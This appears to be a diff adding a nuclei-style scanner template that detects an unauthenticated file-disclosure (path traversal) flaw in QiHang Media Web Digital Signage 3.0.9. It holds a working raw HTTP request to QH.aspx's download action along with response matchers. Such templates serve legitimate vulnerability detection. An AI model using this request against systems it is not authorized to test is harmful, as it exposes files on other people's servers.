@@ -1,0 +1,46 @@
+id: qihang-media-lfi
+name: QiHang Media Web (QH.aspx) Digital Signage 3.0.9 - Arbitrary File Disclosure
+author: gy741
+severity: high
+description: The QiHang Media Web application suffers from an unauthenticated file disclosure vulnerability when input passed thru the filename parameter when using the download action or thru path parameter when using the getAll action is not properly verified before being used. This can be exploited to disclose contents of files and directories from local resources.
+tags:
+- qihang
+- lfi
+- disclosure
+- vuln
+- nuclei
+references:
+- https://www.zeroscience.mk/en/vulnerabilities/ZSL-2020-5581.php
+info:
+  cwe-id: CWE-22
+  cvss-score: 8.6
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /QH.aspx?responderId=ResourceNewResponder&action=download&fileName=.%2fQH.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Connection: close
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - filename=QH.aspx
+    - application/zip
+    case-insensitive: true
+  - type: word
+    condition: and
+    words:
+    - QH.aspx.cs
+    - QiHang.Media.Web.QH
+  - type: status
+    status:
+    - 200
